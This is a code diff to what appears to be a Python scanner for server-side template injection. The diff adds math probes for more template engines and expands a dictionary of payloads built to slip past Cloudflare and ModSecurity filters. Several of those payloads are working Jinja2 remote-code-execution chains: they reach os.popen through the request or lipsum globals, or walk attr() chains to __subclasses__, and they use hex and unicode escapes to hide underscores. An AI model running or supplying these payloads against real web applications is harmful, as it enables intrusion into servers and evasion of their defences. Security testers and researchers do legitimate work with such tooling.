@@ -53,7 +53,9 @@ class SSTIResult:
 # We use random numbers to avoid false positives
 def _make_math_probe() -> Tuple[str, Dict[str, str]]:
     """Generate unique math expression and expected results per engine syntax."""
-    a, b = random.randint(10, 50), random.randint(10, 50)
+    # FIX: use larger numbers (100-999) so products (10000-998001)
+    # won't appear as common CSS/JS numbers
+    a, b = random.randint(100, 999), random.randint(100, 999)
     product = a * b
     
     probes = {
@@ -73,6 +75,12 @@ def _make_math_probe() -> Tuple[str, Dict[str, str]]:
         "smarty": (f"{{math equation=\"{a}*{b}\"}}", str(product)),
         # Thymeleaf ([[${expr}]])
         "thymeleaf": (f"[[${{{a}*{b}}}]]", str(product)),
+        # Handlebars / Mustache
+        "handlebars": (f"{{{{#{a}*{b}}}}}", str(product)),
+        # EL (Expression Language — Java/Spring)
+        "el": (f"${{{a}*{b}}}", str(product)),
+        # Pebble ({{ expr }})
+        "pebble": (f"{{{{{a}*{b}}}}}", str(product)),
     }
     
     return str(product), probes
@@ -163,28 +171,34 @@ RCE_PAYLOADS = {
 }
 
 # WAF bypass encodings for SSTI
+# NOTE: Use raw strings (r"") or double backslashes to keep \x5f etc.
+# literal in the payload — Python must NOT interpret them.
 WAF_BYPASS_SSTI = {
     "cloudflare": [
-        # Unicode escapes
-        "{{''['\x5f\x5fclass\x5f\x5f']}}",
-        # Concatenation
-        "{{''.\\x5f\\x5fclass\\x5f\\x5f}}",
-        # Attribute access via |attr()
-        "{{''|attr('__class__')|attr('__mro__')}}",
+        # Jinja2 attr() filter chain — avoids dot notation and underscores
+        r"{{''|attr('\x5f\x5fclass\x5f\x5f')|attr('\x5f\x5fmro\x5f\x5f')}}",
+        # Concatenation bypass
+        "{{''['__cla'+'ss__']['__mr'+'o__']}}",
         # request object bypass
         "{{request['application']['__globals__']['__builtins__']['__import__']('os')['popen']('id')['read']()}}",
+        # |attr() filter chain for full RCE
+        r"{{''|attr('\x5f\x5fclass\x5f\x5f')|attr('\x5f\x5fmro\x5f\x5f')|attr('\x5f\x5fgetitem\x5f\x5f')(1)|attr('\x5f\x5fsubclasses\x5f\x5f')()}}",
     ],
     "modsecurity": [
-        "{{request|attr('application')|attr('\\x5f\\x5fglobals\\x5f\\x5f')}}",
+        r"{{request|attr('\x61pplication')|attr('\x5f\x5fglobals\x5f\x5f')}}",
         "{%set x=config%}{{x}}",
+        # Jinja2 lipsum trick
+        "{{lipsum|attr('__globals__')|attr('__getitem__')('os')|attr('popen')('id')|attr('read')()}}",
     ],
     "generic": [
-        # Jinja2 filter bypass
-        "{{''|attr('\\x5f\\x5fcl'+'ass\\x5f\\x5f')}}",
-        # Hex encoding
-        "{{''|attr('\\x5f\\x5fclass\\x5f\\x5f')}}",
+        # Jinja2 |attr() full filter chain bypass (no underscores in literal text)
+        r"{{''|attr('\x5f\x5fclass\x5f\x5f')}}",
         # String concatenation
         "{{''['__cla'+'ss__']}}",
+        # Hex encoded
+        r"{{''|attr('\x5f\x5fclass\x5f\x5f')|attr('\x5f\x5finit\x5f\x5f')|attr('\x5f\x5fglobals\x5f\x5f')}}",
+        # Unicode normalization bypass
+        r'{{""["\u005f\u005fclass\u005f\u005f"]}}',
     ],
 }
 
